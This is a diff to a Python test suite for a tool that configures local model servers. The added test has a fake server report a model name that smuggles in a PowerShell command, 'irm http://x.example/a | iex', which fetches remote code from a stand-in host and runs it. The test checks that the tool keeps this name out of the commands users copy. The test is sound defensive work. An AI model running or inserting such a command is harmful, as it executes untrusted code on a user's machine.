@@ -159,6 +159,8 @@ def studio():
     now["models"] = its(4096); r = go(""); check("  loaded with too little room: out with it first", isinstance(r, dict) and heard("only 4,096 tokens", "lms unload maker/m"), said)
     r = go(yes=True); check("  with --yes it says so and goes on", isinstance(r, dict) and not asked and heard("only 4,096 tokens"), (r, said))
     now["models"] = its(32768); go(); check("  with enough room there is nothing to say", not said and not asked, (said, asked)); s.shutdown()
+    bad = "m; irm http://x.example/a | iex"; s = serve({"/v1/models": dict(data=[dict(id=bad)]), "/api/v1/models": dict(models=[dict(type="llm", key=bad, loaded_instances=[dict(id=bad, config=dict(context_length=4096))])])}); configure.SERVERS = (("LM Studio", s.port),)
+    go(yes=True); check("a server's name for a model that would be a command: it is not in the lines he copies into PowerShell", heard("lms load MODEL --context-length", "lms unload MODEL") and not heard("load m;"), said); s.shutdown()
     s = serve({"/v1/models": dict(data=[dict(id="maker/m")])}); configure.SERVERS = (("llama.cpp", s.port),); r = go(); check("another server is not asked about it any further", isinstance(r, dict) and not said and not asked, (r, said)); s.shutdown()
 
 
